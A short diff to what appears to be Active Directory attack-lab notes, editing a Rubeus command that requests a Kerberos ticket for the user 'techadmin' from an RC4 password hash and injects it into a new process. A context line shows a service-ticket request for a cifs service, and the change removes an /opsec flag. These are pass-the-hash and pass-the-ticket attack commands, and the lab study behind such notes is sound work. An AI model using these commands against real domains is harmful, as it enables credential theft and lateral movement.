@@ -45,5 +45,5 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgs /service:cifs/e
 ```
 
 ```
-.\Loader.exe -path .\Rubeus.exe -args asktgt /user:techadmin /rc4:89b328bd1f40c088e1ba7646013a867a /opsec /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+.\Loader.exe -path .\Rubeus.exe -args asktgt /user:techadmin /rc4:89b328bd1f40c088e1ba7646013a867a /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 ```
